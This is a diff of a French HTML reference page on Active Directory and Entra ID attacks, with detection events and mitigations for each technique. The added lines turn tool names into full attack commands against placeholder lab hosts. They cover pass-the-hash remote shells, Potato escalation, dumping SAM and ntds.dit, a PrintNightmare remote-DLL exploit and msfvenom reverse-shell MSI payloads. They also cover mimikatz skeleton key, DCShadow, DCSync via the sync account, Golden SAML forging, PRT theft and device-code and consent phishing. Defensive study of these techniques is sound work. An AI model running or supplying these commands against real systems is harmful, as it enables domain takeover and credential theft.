+      <div class="ad-point">Sans PKINIT, PassTheCert (AlmondOffSec) : <code>certipy cert -pfx administrateur.pfx -nocert -out administrateur.key</code> et <code>-nokey -out administrateur.crt</code>, puis <code>python3 passthecert.py -action add_computer -crt administrateur.crt -key administrateur.key -domain domaine.lab -dc-ip 10.0.0.10</code> ou <code>PassTheCert.exe --server dc01.domaine.lab --cert-path administrateur.pfx --start-tls --whoami</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-execution-distante" aria-label="Exécution distante" data-panneau="execution-distante">
       <h2>Exécution distante</h2>
@@ -2237,9 +2280,9 @@
       <div class="ad-point"><strong>WinRM</strong> : <code>4624</code> type 3, journaux PowerShell <code>4103/4104</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : LAPS (un mot de passe local par machine), surveillance <code>7045</code>/<code>4697</code>, restreindre WinRM.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; domaine/administrateur srv01.domaine.lab</code></div>
-      <div class="ad-point"><code>impacket-wmiexec</code>, <code>impacket-atexec</code>, <code>impacket-dcomexec</code></div>
-      <div class="ad-point"><code>crackmapexec winrm srv01.domaine.lab -u administrateur -H &lt;hash&gt; -x whoami</code></div>
+      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; domaine/administrateur@<span class="ad-a"></span>10.0.0.11</code> — la cible fait partie de la chaîne d&rsquo;identité (<code>domaine/utilisateur:motdepasse@cible</code>) ; PSEXEC dépose un service, bruyant (7045).</div>
+      <div class="ad-point"><code>impacket-wmiexec</code> et <code>impacket-smbexec</code> (shells semi-interactives, plus discrètes), <code>impacket-atexec</code> et <code>impacket-dcomexec</code> — même chaîne <code>domaine/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.11</code> ; <code>atexec</code> prend la commande en dernier argument.</div>
+      <div class="ad-point"><code>nxc winrm 10.0.0.11 -u administrateur -H &lt;hash&gt; -X whoami</code> (NetExec, successeur de CrackMapExec : <code>-X</code> = PowerShell, <code>-x</code> = cmd) ; <code>evil-winrm -i 10.0.0.11 -u administrateur -H &lt;hash&gt;</code> pour un shell complet.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-potato" aria-label="Potato" data-panneau="potato">
       <h2>Potato</h2>
@@ -2261,8 +2304,8 @@
       <div class="ad-point">Processus inconnus sous un compte de service.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer le privilège aux services qui n&rsquo;en ont pas besoin.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>GodPotato -cmd &quot;cmd /c whoami&quot;</code></div>
-      <div class="ad-point"><code>GenericPotato</code>, <code>JuicyPotatoNG</code></div>
+      <div class="ad-point"><code>GodPotato.exe -cmd &quot;cmd /c whoami&quot;</code> — Windows Server 2012 à 2022 / 8 à 11, avec SeImpersonate (comptes de service) ; <code>JuicyPotatoNG.exe -t '*' -p cmd.exe -a '/c whoami' -c '{CLSID}'</code> quand GodPotato échoue.</div>
+      <div class="ad-point"><code>GenericPotato.exe -m Auto -p cmd.exe -a '/c whoami' -e NamedPipe</code> (ou <code>-e HTTP -l 8888 -i 127.0.0.1</code>) ; <code>PrintSpoofer.exe -i -c cmd</code> reste valable quand le spouleur d&rsquo;impression tourne.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-privileges" aria-label="Privilèges abusables" data-panneau="privileges">
       <h2>Privilèges abusables</h2>
@@ -2284,8 +2327,9 @@
       <div class="ad-point"><strong>4703</strong> : changement de privilèges d&rsquo;un jeton ; <strong>4672</strong> : ouverture avec privilèges spéciaux.</div>
       <div class="ad-point"><strong>Parade</strong> : <code>whoami /priv</code> sur chaque compte de service, retirer ce qui n&rsquo;est pas nécessaire.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Référence <strong>Priv2Admin</strong> (hatRiot / token-priv) — tableau des escalades par privilège</div>
-      <div class="ad-point"><code>robocopy /B</code> et <code>diskshadow</code> pour SeBackup, <code>GodPotato</code> pour SeImpersonate</div>
+      <div class="ad-point">Référence <strong>Priv2Admin</strong> (hatRiot / token-priv) — tableau des escalades par privilège ; <code>whoami /priv</code> pour lire les siens.</div>
+      <div class="ad-point">SeBackup : <code>robocopy C:\Windows\System32\config C:\exfil SYSTEM SAM SECURITY /B</code> (droits de sauvegarde) ; <code>diskshadow /s script.txt</code> (<code>set context persistent nowriters</code>, <code>begin backup</code>, <code>add volume C: alias c</code>, <code>create</code>, <code>expose %c% Z:</code>, <code>end backup</code>) puis copier <code>Z:\Windows\NTDS\ntds.dit</code>.</div>
+      <div class="ad-point">SeImpersonate / SeAssignPrimaryToken : <code>GodPotato</code> (fiche Potato) ; SeTakeOwnership / SeRestore : prendre un binaire de service puis le remplacer ; SeLoadDriver : charger un pilote vulnérable (Capcom) puis exploiter son exécution noyau.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-integres" aria-label="Groupes intégrés" data-panneau="groupes-integres">
       <h2>Groupes intégrés</h2>
@@ -2333,7 +2377,8 @@
       <div class="ad-point">Pilotes inattendus dans <code>C:\Windows\System32\spool\drivers\w32x86</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : correctifs de 2021, <code>RestrictDriverInstallationToAdministrators</code>, arrêter le spooler partout où il est inutile.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PoC publics multiples depuis juin-juillet 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
+      <div class="ad-point"><code>./CVE-2021-1675.py 'domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10' '\\10.0.0.50\partage\mal.dll'</code> (cube0x0) — <code>AddPrinterDriverEx</code> avec une DLL distante ; scanner : <code>itwasalladream -u utilisateur -p motdepasse -d domaine.lab 10.0.0.0/24</code> (byt3bl33d3r).</div>
+      <div class="ad-point">Local : <code>calebstewart/CVE-2021-1675</code> (LPE) ; Metasploit <code>exploit/windows/dcerpc/cve_2021_1675_printnightmare</code>. Correctifs de juin et juillet 2021, encore rentable sur les postes non patchés ou avec <code>RestrictDriverInstallationToAdministrators</code> à 0.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-uac-bypass" aria-label="Contournement d&#39;UAC" data-panneau="uac-bypass">
       <h2>Contournement d&#39;UAC</h2>
@@ -2354,8 +2399,8 @@
       <div class="ad-point"><strong>4688</strong> avec <code>fodhelper.exe</code> en processus parent ; écritures de clés <code>ms-settings</code> dans HKCU.</div>
       <div class="ad-point"><strong>Parade</strong> : UAC au maximum ne bloque pas tout — traiter les admins locaux comme des admins, restreindre les comptes.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Répertoire <strong>UACME</strong> — référence des méthodes par version de Windows</div>
-      <div class="ad-point">PowerUp (<code>Invoke-AllChecks</code>) signale les pistes locales</div>
+      <div class="ad-point">Répertoire <strong>UACME</strong> (hfiref0x) : <code>akagi64.exe &lt;numéro_de_méthode&gt; [commande]</code>, par exemple <code>akagi64.exe 61 c:\windows\system32\cmd.exe</code> — la table des méthodes par version de Windows est dans le README ; les binaires ne sont pas fournis, à compiler soi-même.</div>
+      <div class="ad-point">PowerUp <code>Invoke-PrivescAudit</code> signale les pistes locales ; <code>whoami /groups | findstr Mandatory</code> lit le niveau d&rsquo;intégrité (<code>High</code> = déjà élevé, <code>Medium</code> = contournable).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-always-install-elevated" aria-label="Always Install Elevated" data-panneau="always-install-elevated">
       <h2>Always Install Elevated</h2>
@@ -2377,8 +2422,9 @@
       <div class="ad-point"><strong>4688</strong> : <code>msiexec</code> lancé avec les droits SYSTEM hors déploiement légitime.</div>
       <div class="ad-point"><strong>Parade</strong> : retirer la GPO qui pose la clé machine — sans elle, l&rsquo;attaque est morte.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>powerup.bat</code> ou <code>Get-AlwaysInstallElevated</code> pour la vérification.</div>
-      <div class="ad-point"><code>msfvenom -p windows/x64/exec CMD='...' -f msi &gt; payload.msi</code> puis <code>msiexec /q /i payload.msi</code>.</div>
+      <div class="ad-point">Vérifier : <code>reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</code> et la même clé sous <code>HKCU</code> — deux <code>0x1</code> ; PowerUp <code>Get-RegistryAlwaysInstallElevated</code> (ou <code>Invoke-PrivescAudit</code>).</div>
+      <div class="ad-point"><code>msfvenom -p windows/x64/exec CMD='net localgroup administrators utilisateur /add' -f msi &gt; payload.msi</code> puis <code>msiexec /quiet /qn /i payload.msi</code> — exécuté en SYSTEM, sans élévation ; <code>-p windows/x64/shell_reverse_tcp LHOST=… LPORT=… -f msi</code> pour un shell.</div>
+      <div class="ad-point">Sans msfvenom : PowerUp <code>Write-UserAddMSI</code> génère <code>UserAdd.msi</code> (ajoute l&rsquo;utilisateur courant au groupe Administrateurs), à lancer par <code>msiexec /q /i UserAdd.msi</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-services-faibles" aria-label="Services Windows faibles" data-panneau="services-faibles">
       <h2>Services Windows faibles</h2>
@@ -2400,8 +2446,9 @@
       <div class="ad-point"><strong>4657</strong> : écritures dans <code>HKLM\SYSTEM\CurrentControlSet\Services</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : ACL par défaut Windows (ne pas desserrer), chemins quotés, audit des services tiers.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>accesschk.exe -uwcqv user *</code> (Sysinternals) — droits sur les services.</div>
-      <div class="ad-point"><code>powerup.bat</code> / <code>Invoke-AllChecks</code> — les trois faiblesses d&rsquo;un coup.</div>
+      <div class="ad-point"><code>accesschk.exe -uwcqv utilisateur *</code> (Sysinternals) — droits sur les services ; <code>sc qc &lt;service&gt;</code> et <code>sc sdshow &lt;service&gt;</code> pour le descripteur brut.</div>
+      <div class="ad-point">PowerUp <code>Invoke-PrivescAudit</code> (alias <code>Invoke-AllChecks</code>) signale les trois faiblesses ; puis <code>Get-UnquotedService</code>, <code>Get-ModifiableServiceFile</code>, <code>Get-ModifiableService</code> et <code>Invoke-ServiceAbuse -Name &lt;service&gt; -UserName utilisateur -Password 'MotDePasse1!' -LocalGroup Administrators</code> (ou <code>-Command</code>).</div>
+      <div class="ad-point">Réparer le binaire tracé : <code>Invoke-ServiceAbuse</code> remet le service en état après exécution ; sans PowerUp, remplacer le binaire du chemin non quoté puis <code>sc stop &lt;service&gt;</code> et <code>sc start &lt;service&gt;</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-skeleton-key" aria-label="Skeleton Key" data-panneau="skeleton-key">
       <h2>Skeleton Key</h2>
@@ -2423,7 +2470,7 @@
       <div class="ad-point">Injections dans LSASS : journal Sysmon, accès au processus.</div>
       <div class="ad-point"><strong>Parade</strong> : Credential Guard sur les DC, redémarrer les DC après incident, détection d&rsquo;injection.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>misc::skeleton</code></div>
+      <div class="ad-point">Sur le DC en SYSTEM : mimikatz <code>misc::skeleton</code> — le mot de passe <code>mimikatz</code> ouvre toutes les sessions du domaine jusqu&rsquo;au redémarrage du DC ; <code>/letaes</code> pour ne patcher qu&rsquo;AES. Trace : des 4769 en RC4 (etype 0x17) pour des comptes qui n&rsquo;utilisent plus RC4, délivrés par ce DC.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dcshadow" aria-label="DCShadow" data-panneau="dcshadow">
       <h2>DCShadow</h2>
@@ -2445,7 +2492,8 @@
       <div class="ad-point"><strong>5136</strong> dont l&rsquo;auteur est un compte machine inconnu ; détection dédiée de Defender for Identity.</div>
       <div class="ad-point"><strong>Parade</strong> : surveiller les objets ordinateurs, segmenter le réseau de réplication.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>lsadump::dcshadow</code> — deux instances : l&rsquo;une enregistre, l&rsquo;autre pousse.</div>
+      <div class="ad-point">Deux mimikatz : en SYSTEM, <code>lsadump::dcshadow /object:CN=SRV01,CN=Computers,DC=domaine,DC=lab /attribute:spn /value:cifs/srv01</code> ; dans la seconde instance (admin du domaine) <code>lsadump::dcshadow /push</code> — l&rsquo;objet est répliqué comme s&rsquo;il venait d&rsquo;un autre DC, sans événement de modification.</div>
+      <div class="ad-point"><code>/multiple</code> pour plusieurs attributs, <code>/clean</code> pour retirer, <code>/manualregister</code> + <code>/manualpush</code> + <code>/manualunregister</code> pour garder la main, <code>/viewreplication</code> et <code>/stack</code> pour observer la réplication.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adminsdholder" aria-label="AdminSDHolder" data-panneau="adminsdholder">
       <h2>AdminSDHolder</h2>
@@ -2467,7 +2515,8 @@
       <div class="ad-point">Changements de droits sur les comptes protégés, toutes les heures (SDProp).</div>
       <div class="ad-point"><strong>Parade</strong> : auditer cet objet, alerter sur toute écriture, comparer les droits des comptes protégés à une liste de référence.</div>
       <h3>Outils</h3>
-      <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All</code></div>
+      <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All -Verbose</code> ; la propagation SDProp (toutes les 60 minutes) recopie le descripteur sur tous les comptes protégés — administrateurs compris.</div>
+      <div class="ad-point">Impacket : <code>impacket-dacledit -action write -target 'CN=AdminSDHolder,CN=System,DC=domaine,DC=lab' -principal utilisateur -rights FullControl domaine.lab/utilisateur:motdepasse@<span class="ad-a"></span>10.0.0.10</code> ; retirer l&rsquo;ACE ensuite avec <code>-action remove</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sid-history" aria-label="SID History" data-panneau="sid-history">
       <h2>SID History</h2>
@@ -2489,8 +2538,8 @@
       <div class="ad-point"><strong>5136</strong> sur <code>sIDHistory</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : vider les SID History inutiles après migration, alerte sur l&rsquo;attribut, filtre de SID sur les confiances.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>addsid.py</code> (Impacket) — écriture par LDAPS</div>
-      <div class="ad-point">mimikatz <code>sid::modify</code></div>
+      <div class="ad-point">Sur un DC, en SYSTEM : mimikatz <code>sid::patch</code> puis <code>sid::add /sam:utilisateur /new:S-1-5-21-…-512</code> — l&rsquo;utilisateur porte désormais le SID des Domain Admins (ou d&rsquo;un domaine parent) ; <code>sid::clear /sam:utilisateur</code> efface l&rsquo;historique, <code>sid::modify /sam:… /new:…</code> réécrit le <code>objectSid</code> lui-même.</div>
+      <div class="ad-point">Par LDAPS en admin du domaine : PowerView <code>Set-DomainObject -Identity utilisateur -Set @{'sidHistory'='S-1-5-21-…-512'}</code> — certains DC exigent en plus <code>SeTcbPrivilege</code> ; Impacket n&rsquo;a pas d&rsquo;outil dédié (<code>addsid.py</code> n&rsquo;existe pas).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-krbtgt-double-reset" aria-label="krbtgt : réinitialiser deux fois" data-panneau="krbtgt-double-reset">
       <h2>krbtgt : réinitialiser deux fois</h2>
@@ -2512,7 +2561,7 @@
       <div class="ad-point">Réinitialiser deux fois trop vite : la deuxième touche encore l&rsquo;ancienne clé.</div>
       <div class="ad-point">Oublier les DC en lecture seule (RODC) et les sites déconnectés : la réplication doit être complète.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Reset-KrbtgtKey.ps1</code> (Microsoft), <code>Get-ADReplicationPartnerMetadata</code> pour vérifier la réplication.</div>
+      <div class="ad-point"><code>Reset-KrbtgtKey.ps1</code> (script Microsoft « Reset the krbtgt password ») — deux passes avec attente de réplication ; vérifier avec <code>Get-ADReplicationPartnerMetadata -Target * -Scope Forest -Server dc01.domaine.lab | Select-Object Server,LastReplicationSuccess</code> ou <code>repadmin /showrepl dc01.domaine.lab</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-ssp" aria-label="SSP personnalisé" data-panneau="ssp">
       <h2>SSP personnalisé</h2>
@@ -2554,8 +2603,8 @@
       <div class="ad-point">Microsoft pousse l&rsquo;authentification par application (sans compte de service) : les nouveaux déploiements s&rsquo;en protègent.</div>
       <div class="ad-point"><strong>Parade</strong> : serveur Entra Connect en Tier 0, alerte sur les connexions du compte de synchro, migration vers l&rsquo;authentification par application.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SyncAttack</code> (fox-it) — extraction des secrets de synchro</div>
-      <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm) — connexion avec ces identifiants</div>
+      <div class="ad-point"><code>adconnectdump.py -k -no-pass -dc-ip 10.0.0.10 'DOMAINE\administrateur@<span class="ad-a"></span>aadconnect.domaine.lab'</code> (dirkjanm/adconnectdump, depuis Windows avec <code>ADSyncQuery.exe</code> dans le répertoire) — extrait le mot de passe du compte <code>MSOL_…</code> et la clé DPAPI ; <code>-hashes</code> ou <code>domaine/utilisateur:motdepasse@hote</code> à la place de <code>-k</code> ; <code>ADSyncCertDump.exe &lt;empreinte&gt; &lt;client_id&gt; &lt;tenant_id&gt;</code> pour les installations à principal de service (2025+).</div>
+      <div class="ad-point">Avec le compte <code>MSOL_…</code> : <code>impacket-secretsdump -just-dc domaine.lab/MSOL_xxxx:motdepasse@<span class="ad-a"></span>10.0.0.10</code> (DCSync) ; <code>adconnectdump.py --existing-db --from fichier.txt</code> hors ligne. Les anciens outils (<code>SyncAttack</code>, <code>AzureADConnectAuthentication</code>) ne sont plus en ligne.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-syncvalence" aria-label="Syncvalence" data-panneau="syncvalence">
       <h2>Syncvalence</h2>
@@ -2574,8 +2623,8 @@
       <div class="ad-point">⚠️ Le <strong>nom</strong> et la conférence d&rsquo;origine (Black Hat Europe 2025) n&rsquo;ont pas pu être vérifiés dans les sources publiques — le mécanisme ci-dessus, lui, est vérifié par les outils cités. À relire avant publication.</div>
       <div class="ad-point"><strong>Détection</strong> : alerte sur les connexions admin global du compte de synchronisation ; serveur en Tier 0.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>SyncAttack</code> (fox-it)</div>
-      <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm)</div>
+      <div class="ad-point">Même outillage que la fiche « Compte de synchronisation » : <code>adconnectdump.py -k -no-pass -dc-ip 10.0.0.10 'DOMAINE\administrateur@<span class="ad-a"></span>aadconnect.domaine.lab'</code> (dirkjanm/adconnectdump) rend le compte <code>MSOL_…</code>, puis <code>impacket-secretsdump -just-dc domaine.lab/MSOL_xxxx:motdepasse@<span class="ad-a"></span>10.0.0.10</code>.</div>
+      <div class="ad-point">La bascule vers admin global se joue ensuite dans Entra Connect (règles de synchronisation) ; les anciens dépôts <code>SyncAttack</code> (fox-it) et <code>AzureADConnectAuthentication</code> (dirkjanm) ont été supprimés — ne pas les citer comme sources exécutables.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-seamless-sso" aria-label="Seamless SSO" data-panneau="seamless-sso">
       <h2>Seamless SSO</h2>
@@ -2598,9 +2647,9 @@
       <div class="ad-point">Journaux de connexions Entra (corrélations Seamless SSO).</div>
       <div class="ad-point"><strong>Parade</strong> : réinitialiser la clé du compte, MFA conditionnelle, envisager la désactivation.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>impacket-ticketer -aesKey &lt;clé&gt; -domain-sid &lt;sid&gt; -domain &lt;GUID tenant&gt; -spn HTTP/autologon.microsoftazuread-sso.com utilisateur</code></div>
-      <div class="ad-point"><code>roadtx browser --autologin</code></div>
-      <div class="ad-point">AADInternals pour la rotation de la clé</div>
+      <div class="ad-point">Clé du compte <code>AZUREADSSOACC</code> (sur le DC synchronisé) : <code>impacket-secretsdump -just-dc-user AZUREADSSOACC domaine.lab/administrateur@<span class="ad-a"></span>10.0.0.10</code> ; AADInternals <code>Get-AADIntDesktopSSO -AccessToken &lt;jeton_PTA&gt;</code> lit le statut, <code>Set-AADIntDesktopSSO -AccessToken &lt;jeton_PTA&gt; -DomainName domaine.lab -Password 'NouveauMdp!'</code> fait tourner la clé.</div>
+      <div class="ad-point">Forger le ticket : AADInternals <code>Get-AADIntKerberosTicket -Password &lt;mdp_AZUREADSSOACC&gt; -Sid &lt;SID_utilisateur&gt; -AADUserPrincipalName utilisateur@<span class="ad-a"></span>domaine.lab</code> (RC4 ou <code>-Crypto AES</code>), ou Impacket <code>ticketer.py -aesKey &lt;clé&gt; -domain-sid &lt;SID&gt; -domain &lt;royaume_du_compte&gt; -spn HTTP/autologon.microsoftazuread-sso.com utilisateur</code>.</div>
+      <div class="ad-point">L&rsquo;utiliser : <code>roadtx desktopsso -t &lt;tenant&gt; --krbtoken &lt;ticket_base64&gt; -r msgraph --tokens-stdout</code> (WS-Trust <code>windowstransport</code>) ; sans <code>--krbtoken</code>, la même commande envoie utilisateur et mot de passe (<code>usernamemixed</code>).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-cloud-kerberos-trust" aria-label="Cloud Kerberos trust" data-panneau="cloud-kerberos-trust">
       <h2>Cloud Kerberos trust</h2>
@@ -2619,8 +2668,9 @@
       <div class="ad-point">L&rsquo;abus du <strong>SID History</strong> dans les TGT partiels est documenté par dirkjanm (« Domain Admin from Azure AD »).</div>
       <div class="ad-point"><strong>Parade</strong> : traiter AZUREADKERBEROS comme Tier 0, surveiller les 4768/4769 le concernant, surveiller le SID History.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>roadtx</code> — jetons et TGT partiels côté cloud</div>
-      <div class="ad-point">Référence : dirkjanm.io, « Obtaining Domain Admin from Azure AD via Cloud Kerberos Trust »</div>
+      <div class="ad-point"><code>roadtx gettokens -u admin@<span class="ad-a"></span>tenant.onmicrosoft.com -p mdp -r aadgraph</code> (Global Admin ou Hybrid Identity Admin), puis les scripts de dirkjanm/ROADtools_hybrid : <code>python modifyuser.py -a &lt;objet_sync&gt; -sid &lt;SID_nouveau_compte&gt; -sam newsamname</code> et <code>python partialtofulltgt.py DOMAINE.LAB/hybrid -f roadtx.prt</code> — le TGT partiel devient complet.</div>
+      <div class="ad-point"><code>python setcert.py 10.0.1.1 -t 'POSTE01$' -u 'DOMAINE\POSTE01$' -p &lt;mdp_machine&gt;</code> pose un certificat de compte machine ; <code>python createsynaccount.py -i Sync_AADCONNECTSERVER_&lt;guid&gt;</code> crée un compte de synchronisation fantôme : DCSync depuis le cloud.</div>
+      <div class="ad-point">Condition : le DC voit <code>login.microsoftonline.com</code> (ligne de mire) et l&rsquo;objet ordinateur synchronisé garde son SID on-prem ; variante AADInternals <code>Set-AADIntAzureADObject</code> pour réécrire le <code>msDS-KeyCredentialLink</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-prt-theft" aria-label="Vol de PRT" data-panneau="prt-theft">
       <h2>Vol de PRT</h2>
@@ -2639,8 +2689,9 @@
       <div class="ad-point">Pour <code>roadtx winhello</code>, la clé NGC se récupère via le conteneur DKM du tenant (Global Admin requis).</div>
       <div class="ad-point"><strong>Parade</strong> : TPM obligatoire, accès conditionnel exigeant la conformité de l&rsquo;appareil, Credential Guard.</div>
       <h3>Outils</h3>
-      <div class="ad-point">mimikatz <code>sekurlsa::cloudap</code></div>
-      <div class="ad-point"><code>roadtx prt</code>, <code>roadtx importprt</code>, <code>roadtx gettokens</code></div>
+      <div class="ad-point">mimikatz <code>sekurlsa::cloudap</code> (en SYSTEM) — affiche le PRT, la <code>KeyValue</code> (clé dérivée, à déchiffrer avec le <code>Nonce</code> de la session) ; <code>roadtx describe</code> vérifie un PRT extrait.</div>
+      <div class="ad-point">Utiliser le PRT volé : <code>roadtx prtauth --prt &lt;PRT&gt; --prt-sessionkey &lt;clé_dérivée&gt; -c azcli -r azrm</code> (ou <code>-c msgraph -r msgraph --tokens-stdout</code>) ; <code>roadtx browserprtauth -url https://office.com</code> ouvre une session navigateur.</div>
+      <div class="ad-point">En demander un neuf : <code>roadtx prt -u utilisateur@<span class="ad-a"></span>domaine.lab -p motdepasse --key-pem blogdevice.key --cert-pem blogdevice.pem</code> (appareil enregistré par <code>roadtx device</code>), ou renouveler le volé : <code>roadtx prt -a renew --prt &lt;PRT&gt; --prt-sessionkey &lt;clé&gt;</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adfs-golden" aria-label="Golden Federation" data-panneau="adfs-golden">
       <h2>Golden Federation</h2>
@@ -2660,9 +2711,9 @@
       <div class="ad-point"><strong>Détection</strong> : <strong>4662</strong> sur le conteneur DKM, connexions SAML sans session interactive, voyages impossibles.</div>
       <div class="ad-point"><strong>Parade</strong> : migrer hors ADFS (Entra ID natif), rotation des certificats, serveur ADFS en Tier 0.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ADFSDump</code> (Mandiant / Douglas Bienstock) — certificat + clé DKM</div>
-      <div class="ad-point">mimikatz / PoC Golden SAML pour la forge</div>
-      <div class="ad-point">Contexte historique : SolarWinds (2020)</div>
+      <div class="ad-point">Sur le serveur AD FS, avec le compte de service (base WID) : <code>ADFSDump.exe /domain:domaine.lab /server:adfs01.domaine.lab</code> (Mandiant) — certificat de signature chiffré et clé DKM sortent.</div>
+      <div class="ad-point">Forger : <code>python ADFSpoof.py -b EncryptedPfx.bin DkmKey.bin dump</code> déchiffre le PFX, puis <code>python ADFSpoof.py -b EncryptedPfx.bin DkmKey.bin -s sts.domaine.lab o365 --upn administrateur@<span class="ad-a"></span>domaine.lab --objectguid {GUID}</code> (ou <code>saml2 --endpoint https://app.domaine.lab/saml --nameid administrateur@<span class="ad-a"></span>domaine.lab --rpidentifier monapp --assertions '…'</code>).</div>
+      <div class="ad-point">Maintenu : <code>roadtx decryptadfskey EncryptedPfx.bin DkmKey.bin -o pfx</code> puis <code>roadtx samltoken -c cert.pem -k key.pem -i federated.domaine.lab --upn administrateur@<span class="ad-a"></span>domaine.lab -g &lt;GUID&gt;</code> ; <code>shimit</code> (CyberArk) pour la console AWS.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-device-code-phishing" aria-label="Phishing par code d&#39;appareil" data-panneau="device-code-phishing">
       <h2>Phishing par code d&#39;appareil</h2>
@@ -2684,8 +2735,9 @@
       <div class="ad-point">Alertes : approbation d&rsquo;appareil depuis un endroit où la victime n&rsquo;est pas.</div>
       <div class="ad-point"><strong>Parade</strong> : bloquer le flux device code par accès conditionnel, MFA résistante au phishing (FIDO2), sensibilisation.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ROADtools</code> et scripts OAuth pour le polling du jeton.</div>
-      <div class="ad-point">Page officielle : <code>microsoft.com/devicelogin</code> — l&rsquo;attaque n&rsquo;héberge rien.</div>
+      <div class="ad-point"><code>roadtx gettokens --device-code -c 29d9ed98-a469-4536-ade2-f981bc1d605e -r https://enrollment.manage.microsoft.com/</code> — affiche <code>https://microsoft.com/devicelogin</code> et un code, puis attend que la victime le valide (client « Microsoft Authentication Broker » : le jeton vaut un PRT).</div>
+      <div class="ad-point">Sans roadtx : <code>curl -s -X POST https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/devicecode -d 'client_id=&lt;client_id&gt;&amp;scope=offline_access%20user.read'</code>, puis <code>curl -s -X POST https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/token -d 'grant_type=urn:ietf:params:oauth:grant-type:device_code&amp;client_id=&lt;client_id&gt;&amp;device_code=&lt;code&gt;'</code> — <code>authorization_pending</code> tant que la victime n&rsquo;a pas validé.</div>
+      <div class="ad-point">Ensuite : <code>roadtx describe</code> décode le jeton, <code>roadtx prtauth -c msgraph -r msgraph --prt &lt;PRT&gt; --prt-sessionkey &lt;clé&gt; --tokens-stdout</code> l&rsquo;utilise, <code>roadtx device -n poste-fantome</code> enregistre un appareil.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-consentement-illicite" aria-label="Consentement illicite" data-panneau="consentement-illicite">
       <h2>Consentement illicite</h2>
@@ -2707,8 +2759,9 @@
       <div class="ad-point">Applications enterprise inconnues avec des scopes larges et des connexions Graph massives.</div>
       <div class="ad-point"><strong>Parade</strong> : consentement utilisateur désactivé (ou limité aux éditeurs vérifiés, scopes bas), flux d&rsquo;admin consent, revue des apps enterprise.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Enregistrement d&rsquo;app (portail ou Graph), génération du lien de consentement, puis <code>ROADtools</code> pour l&rsquo;extraction.</div>
-      <div class="ad-point">Audit : <code>Get-MgServicePrincipal</code> et journaux d&rsquo;audit de consentement.</div>
+      <div class="ad-point">Portail Entra → Inscriptions d&rsquo;applications (ou <code>New-MgApplication -DisplayName 'Office Antispam' -SignInAudience AzureADMultipleOrgs</code>), scopes <code>Mail.Read</code>, <code>Files.ReadWrite.All</code>, <code>offline_access</code> ; lien utilisateur : <code>https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/authorize?client_id=&lt;appId&gt;&amp;scope=Mail.Read%20Files.ReadWrite.All%20offline_access&amp;response_type=code&amp;redirect_uri=&lt;uri&gt;</code> ; lien admin : <code>https://login.microsoftonline.com/&lt;tenant&gt;/adminconsent?client_id=&lt;appId&gt;</code>.</div>
+      <div class="ad-point">Échanger le code : <code>POST https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/token</code> (<code>grant_type=authorization_code</code>, <code>client_id</code>, <code>code</code>, <code>redirect_uri</code>, <code>client_secret</code> pour une web app) → refresh token durable ; puis <code>roadtx gettokens --refresh-token &lt;RT&gt; -c &lt;appId&gt; -r https://graph.microsoft.com</code>.</div>
